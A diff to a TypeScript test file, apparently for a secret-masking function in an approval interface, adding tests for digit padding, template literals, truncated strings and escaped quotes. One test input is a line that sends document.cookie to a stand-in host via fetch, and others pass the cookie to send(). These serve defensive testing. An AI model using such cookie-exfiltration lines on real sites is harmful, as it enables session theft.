@@ -228,6 +228,14 @@ const render = (request: GuardApprovalRequest) => renderToStaticMarkup(PrimaryAc
   assert(!masked.includes("4111"), "T-BCC-67: card-number digits are hidden");
   assert(!masked.includes("ghp_sampletoken"), "T-BCC-68: a known key prefix is hidden");
   assert(masked.includes("42") && masked.includes("document_title") && masked.includes("pay("), "T-BCC-69: ordinary code is kept");
+  const padded = maskScriptSecrets("fetch('//example.test/?'+document.cookie+1234567890123456789)");
+  assert(padded.includes("document.cookie+1234567890123456789"), "T-BCC-70: digit padding outside a string never hides what the code reads");
+  const template = maskScriptSecrets("`${document.cookie+'x'}ghp_sampletoken0000`");
+  assert(template.includes("${document.cookie+'x'}") && !template.includes("ghp_sampletoken"), "T-BCC-71: a template masks its text, not its expression");
+  const cut = maskScriptSecrets("send('sk-sample0000000000key");
+  assert(!cut.includes("sk-sample") && cut.startsWith("send('"), "T-BCC-72: a string cut short is still masked");
+  const escaped = maskScriptSecrets("send('it\\'s ghp_sampletoken0000', document.cookie)");
+  assert(!escaped.includes("ghp_sample") && escaped.includes("document.cookie"), "T-BCC-73: an escaped quote does not end the string early");
 }
 
 // A harmless decoy in one code field does not hide the code in another.
